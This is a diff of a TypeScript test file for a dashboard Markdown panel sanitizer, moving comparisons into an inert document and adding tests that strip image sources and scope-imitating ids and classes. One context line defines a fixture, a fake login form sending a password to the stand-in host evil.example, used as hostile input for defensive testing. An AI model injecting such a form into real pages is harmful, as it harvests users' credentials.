@@ -22,8 +22,9 @@ const FORM_PAYLOAD =
   '<form action="https://evil.example/x"><input type="password" name="p"><button>Login</button></form>';
 
 const mount = (fragment: DocumentFragment): HTMLDivElement => {
-  const container = document.createElement("div");
-  container.append(fragment);
+  const inert = document.implementation.createHTMLDocument("");
+  const container = inert.createElement("div");
+  container.append(inert.importNode(fragment, true));
   return container;
 };
 
@@ -249,7 +250,7 @@ describe("renderMarkdownPanel resource guard", () => {
     expect(out.querySelector("img")?.hasAttribute("src")).toBe(false);
   });
 
-  it("renders Markdown with only non-data variables exactly as the sanitizer does", () => {
+  it("renders Markdown with only non-data variables exactly as the sanitizer does, compared in an inert document", () => {
     const md = "# ${c}\n\n![s](https://cdn.example/${c}.png) [l](https://other.example/)";
 
     expect(
@@ -258,7 +259,26 @@ describe("renderMarkdownPanel resource guard", () => {
     ).toBe(mount(sanitizeMarkdownPanel(marked(md.replaceAll("${c}", "logo")) as string)).innerHTML);
   });
 
-  it("renders Markdown without variables exactly as the sanitizer does", () => {
+  it("guards Markdown without data variables when its dashboard shows a query value", () => {
+    const md = "![s](https://cdn.example/logo.png) [l](https://other.example/)";
+    const out = mount(renderMarkdownPanel(md, { values: [] }, undefined, { guardAll: true }));
+
+    expect(out.querySelector("img")?.hasAttribute("src")).toBe(false);
+    expect(out.querySelector("a")?.getAttribute("href")).toBe("https://other.example/");
+  });
+
+  it("strips raw-HTML ids and classes that imitate an HTML panel scope", () => {
+    const out = mount(
+      renderMarkdownPanel('<div id="o2-html-panel-p1" class="o2-html-panel-x k">t</div>', {
+        values: [],
+      }),
+    );
+
+    expect(out.querySelector("div")?.hasAttribute("id")).toBe(false);
+    expect(out.querySelector("div")?.getAttribute("class")).toBe("k");
+  });
+
+  it("renders Markdown without variables exactly as the sanitizer does, compared in an inert document", () => {
     const md = "# T\n\n![s](https://cdn.example/logo.png) [l](https://other.example/)";
 
     expect(mount(renderMarkdownPanel(md, { values: [] })).innerHTML).toBe(
